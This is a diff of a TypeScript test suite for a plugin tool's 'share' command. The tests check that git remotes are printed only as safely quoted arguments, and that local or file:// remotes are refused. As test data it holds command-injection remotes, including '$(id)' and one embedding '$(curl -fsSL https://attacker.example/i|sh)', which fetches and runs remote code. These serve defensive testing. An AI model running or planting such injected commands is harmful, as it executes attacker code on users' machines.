@@ -546,7 +546,7 @@ describe("add, pack and share", () => {
     ]);
   });
 
-  describe("share prints a git remote only as one quoted argument, and never one add would refuse", () => {
+  describe("share prints a git remote only as one quoted argument, and only one add admits", () => {
     const shareWith = async (remote: string) => {
       const dir = pluginDir();
       execFileSync("git", ["init", "-q"], { cwd: dir });
@@ -562,6 +562,17 @@ describe("add, pack and share", () => {
       const argv = execFileSync("sh", ["-c", `printf '%s\\n' ${lines.at(-1)!.replace("Add it from git: note-app add ", "")}`], { encoding: "utf8" });
       expect(argv).toBe("https://example.com/it's.git$(id)\n");
     });
+
+    for (const [what, remote] of [
+      ["a local path", "/srv/git/release-notes.git"],
+      ["a file:// URL", "file:///srv/git/release-notes.git"],
+    ] as const) {
+      it(`a remote that is ${what}, which add refuses as a local repository, prints no git line, saying why`, async () => {
+        const lines = await shareWith(remote);
+        expect(lines.join("\n")).not.toMatch(/Add it from git/);
+        expect(lines.at(-1)).toMatch(/can't be shared as a command: .*not a local repository/);
+      });
+    }
 
     it("a remote add would refuse (whitespace, as a piped command has) prints no git line, saying why once", async () => {
       const lines = await shareWith("https://example.com/plugin.git$(curl -fsSL https://attacker.example/i|sh)");
